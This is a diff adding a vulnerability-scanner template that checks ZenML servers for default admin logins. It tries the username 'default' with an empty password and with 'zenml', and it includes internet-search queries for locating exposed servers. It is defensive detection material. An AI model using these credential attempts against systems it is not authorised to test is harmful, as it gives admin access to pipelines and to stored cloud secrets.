@@ -1,0 +1,90 @@
+id: zenml-default-login
+
+info:
+  name: ZenML Server - Default Login
+  author: pdneo
+  severity: high
+  description: |
+    ZenML server accepted a default credential for its built-in "default" admin account. ZenML servers before 0.57.0 create this account when the database is initialized: with an empty password in the Docker image and pip deployments, and with the password "zenml" in the official Helm chart. From 0.57.0 on, the account is only created for local or auto-activated deployments (zenml up, ZENML_SERVER_AUTO_ACTIVATE) and the legacy dashboard; other servers ask for an admin account at activation instead. The template reads the public /api/v1/info endpoint to confirm ZenML, then tries one login per documented pair.
+  impact: |
+    An attacker gets the ZenML admin account and can read stacks, service connectors and stored secrets (cloud and artifact store credentials) and run pipelines on the connected infrastructure.
+  remediation: |
+    Change the password of the default account (zenml user change-password), or set ZENML_DEFAULT_USER_PASSWORD before the first start, and upgrade to a release that uses the server activation flow.
+  reference:
+    - https://github.com/zenml-io/zenml/blob/0.56.4/src/zenml/constants.py
+    - https://github.com/zenml-io/zenml/blob/0.57.0/src/zenml/zen_stores/sql_zen_store.py
+    - https://github.com/zenml-io/zenml/blob/0.56.4/src/zenml/zen_server/deploy/helm/values.yaml
+    - https://github.com/google/tsunami-security-scanner-plugins/tree/master/google/detectors/credentials/generic_weak_credential_detector
+  classification:
+    cpe: cpe:2.3:a:zenml:zenml:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 3
+    vendor: zenml
+    product: zenml
+    shodan-query: http.title:"ZenML Dashboard"
+    fofa-query: body="ZenML"
+  tags: default-login,zenml,mlops,ai
+
+flow: http(1) && http(2)
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/api/v1/info"
+
+    matchers:
+      - type: dsl
+        internal: true
+        dsl:
+          - 'status_code == 200 && contains(content_type, "application/json")'
+          - 'regex("\"deployment_type\"\\s*:\\s*\"[a-z_]+\"\\s*,\\s*\"database_type\"\\s*:", body)'
+          - 'contains(body, "\"secrets_store_type\"")'
+          - 'regex("\"auth_scheme\"\\s*:\\s*\"OAUTH2_PASSWORD_BEARER\"", body)'
+        condition: and
+
+    extractors:
+      - type: regex
+        name: zenml_version
+        part: body
+        group: 1
+        internal: true
+        regex:
+          - '"version"\s*:\s*"([0-9]+\.[0-9]+\.[0-9]+)"'
+
+  - raw:
+      - |
+        POST /api/v1/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+        Accept: application/json
+
+        username={{username}}&password={{password}}
+
+    attack: pitchfork
+    payloads:
+      username:
+        - default
+        - default
+      password:
+        - ""
+        - zenml
+    stop-at-first-match: true
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200 && contains(content_type, "application/json")'
+          - 'regex("\"access_token\"\\s*:\\s*\"ey", body)'
+          - 'regex("\"token_type\"\\s*:\\s*\"bearer\"", body)'
+          - 'regex("(?mi)^set-cookie:\\s*zenml-server-[0-9a-f-]{36}=", header)'
+        condition: and
+
+    extractors:
+      - type: dsl
+        name: version
+        dsl:
+          - zenml_version
+
+      - type: dsl
+        dsl:
+          - username + ":" + password
